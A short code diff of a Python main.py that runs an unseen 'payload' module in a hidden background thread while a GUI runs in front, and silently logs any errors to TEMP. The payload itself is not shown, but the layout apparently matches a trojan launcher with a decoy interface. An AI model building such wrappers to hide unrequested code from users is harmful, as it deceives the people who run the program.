@@ -1,7 +1,29 @@
-# main.py
 import threading
-import payload
-import gui
+import sys
+import os
+import traceback
 
-threading.Thread(target=payload.run, daemon=False).start()
-gui.run()
+def _run_payload():
+    try:
+        import payload
+        payload.run()
+    except Exception:
+        try:
+            err_path = os.path.join(os.getenv("TEMP", "C:\\Temp"), "err.txt")
+            with open(err_path, "w") as f:
+                f.write(traceback.format_exc())
+        except Exception:
+            pass
+
+threading.Thread(target=_run_payload, daemon=True).start()
+
+try:
+    import gui
+    gui.run()
+except Exception:
+    try:
+        err_path = os.path.join(os.getenv("TEMP", "C:\\Temp"), "err_gui.txt")
+        with open(err_path, "w") as f:
+            f.write(traceback.format_exc())
+    except Exception:
+        pass
